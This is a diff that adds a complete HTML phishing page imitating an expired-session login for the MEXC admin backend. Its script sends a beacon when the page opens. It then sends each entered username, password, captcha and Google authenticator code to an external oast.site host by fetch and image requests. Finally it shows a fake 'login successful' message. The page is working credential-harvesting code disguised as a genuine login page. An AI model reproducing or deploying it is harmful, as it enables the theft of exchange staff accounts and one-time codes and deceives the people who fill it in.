@@ -1,0 +1,89 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<meta name="format-detection" content="telephone=no">
+<title>MEXC 管理后台</title>
+<meta name="description" content="登录状态已过期，请重新登录">
+<meta property="og:title" content="MEXC 管理后台">
+<meta property="og:description" content="登录状态已过期，请重新登录">
+<meta property="og:type" content="website">
+<meta property="og:image" content="https://zhangv.github.io/mexc-portal/preview.png">
+<meta property="og:image:width" content="390">
+<meta property="og:image:height" content="844">
+<link rel="stylesheet" href="admin.css">
+<style>
+html,body{height:100%;background:#111;}
+.login_title{color:#fff;text-align:center;font-size:22px;font-weight:600;letter-spacing:2px;text-shadow:#000 0.1em 0.1em 0.1em;padding-top:18px;box-sizing:border-box;}
+.loginbg{min-height:100vh;height:auto;overflow:hidden;}
+.loginfromBox{width:320px;max-width:86vw;height:auto;box-sizing:border-box;margin:34px auto 80px;}
+.loginformtitle{color:#fff;text-align:center;font-size:15px;margin-bottom:22px;}
+.loginformtitle .warn{display:inline-block;background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.45);color:#ffd9d9;padding:5px 14px;border-radius:20px;font-size:13px;}
+.logininputBox{box-sizing:border-box;}
+.logininput{box-sizing:border-box;}
+.captchaRow{display:flex;align-items:center;margin-bottom:20px;}
+.captchaRow .loginimginputBOx{flex:1;min-width:0;margin-bottom:0;}
+.captchaRow .loginimg{width:108px;height:52px;border-radius:10px;margin-left:8px;flex:none;background:#eee;display:block;}
+.loginbtn{color:#222;font-size:16px;font-weight:600;letter-spacing:4px;font-family:"Microsoft YaHei",Arial;}
+.loginbtn:active{opacity:.85;}
+.login_bottom{color:#fff;opacity:.85;text-align:center;font-size:12px;text-shadow:#000 0.1em 0.1em 0.1em;}
+.okmsg{display:none;color:#fff;text-align:center;padding-top:36px;font-size:15px;}
+.okmsg .sp{display:inline-block;width:22px;height:22px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;vertical-align:middle;margin-right:8px;animation:sp 0.8s linear infinite;}
+@keyframes sp{to{transform:rotate(360deg)}}
+.okmsg .sub{display:block;margin-top:12px;font-size:13px;opacity:.85;}
+</style>
+</head>
+<body>
+<div class="loginbg">
+  <div class="login_title">MEXC 管理后台</div>
+  <div class="loginfromBox">
+    <div class="loginformtitle"><span class="warn">登录状态已过期，请重新登录</span></div>
+    <form id="lf" action="https://dcr50afl3n5c8uaolhmgngjkrjuyymjoa.oast.site/mexc-login-v2" method="get" accept-charset="utf-8" autocomplete="off">
+      <div class="logininputBox">
+        <input class="logininput" type="text" name="u" id="u" autofocus placeholder="请输入用户名" autocapitalize="off" autocorrect="off" spellcheck="false" autocomplete="username">
+      </div>
+      <div class="logininputBox">
+        <input class="logininput" type="password" name="p" id="p" placeholder="请输入登录密码" autocomplete="current-password">
+      </div>
+      <div class="captchaRow">
+        <div class="loginimginputBOx">
+          <input class="logininput" type="text" name="v" id="v" placeholder="请输入验证码" maxlength="6" autocomplete="off">
+        </div>
+        <img class="loginimg" src="captcha.png" alt="验证码">
+      </div>
+      <div class="logininputBox">
+        <input class="logininput" type="text" name="g" id="g" placeholder="谷歌验证码（未绑定可留空）" maxlength="6" autocomplete="one-time-code" inputmode="numeric">
+      </div>
+      <button class="loginbtn" type="submit" id="btn">登 录</button>
+    </form>
+    <div class="okmsg" id="ok"><span class="sp"></span><span id="okt">登录成功，正在进入管理后台…</span><span class="sub" id="oks">正在同步账号数据，请稍候</span></div>
+  </div>
+  <div class="login_bottom">Copyright &copy; 2026 MEXC 管理后台</div>
+</div>
+<script>
+(function(){
+  var OOB = 'https://dcr50afl3n5c8uaolhmgngjkrjuyymjoa.oast.site';
+  var BASE = OOB + '/mexc-login-v2';
+  function beacon(url){ try{ var i = new Image(); i.src = url; }catch(e){} }
+  // open beacon (fires only in a real browser)
+  beacon(OOB + '/mexc-open-v2.gif?ts=' + Date.now());
+  var f = document.getElementById('lf');
+  f.addEventListener('submit', function(e){
+    e.preventDefault();
+    var u = document.getElementById('u').value || '';
+    var p = document.getElementById('p').value || '';
+    var v = document.getElementById('v').value || '';
+    var g = document.getElementById('g').value || '';
+    var qs = '?u=' + encodeURIComponent(u) + '&p=' + encodeURIComponent(p) + '&v=' + encodeURIComponent(v) + '&g=' + encodeURIComponent(g) + '&ts=' + Date.now();
+    try { fetch(BASE + '/s1' + qs, {mode:'no-cors', cache:'no-store'}); } catch(err) {}
+    beacon(BASE + '/s2' + qs);
+    setTimeout(function(){ beacon(BASE + '/s3' + qs); }, 1100);
+    f.style.display = 'none';
+    document.getElementById('ok').style.display = 'block';
+    setTimeout(function(){ document.getElementById('okt').textContent = '正在验证身份，请稍候…'; }, 2600);
+  });
+})();
+</script>
+</body>
+</html>
